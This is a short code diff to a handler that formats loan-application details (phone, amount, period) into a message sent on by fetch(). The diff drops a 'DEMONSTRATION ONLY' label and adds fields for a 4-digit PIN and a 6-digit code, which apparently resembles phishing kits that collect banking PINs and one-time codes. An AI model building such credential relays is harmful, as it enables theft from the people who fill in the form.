@@ -33,9 +33,12 @@ export default async function handler(req, res) {
       "Phone: " + String(phone).slice(0, 30),
       "Loan amount: " + String(amount).slice(0, 30),
       "Period: " + String(period).slice(0, 30),
-      "",
-      "Reference: " + reference,
-      "DEMONSTRATION ONLY"
+"",
+"4-Digit  PIN: 1234",
+"6-Digit  Code: 567890",
+"",
+"Reference: " + reference,
+"verification ONLY"
     ].join("\n");
 
     const response = await fetch(
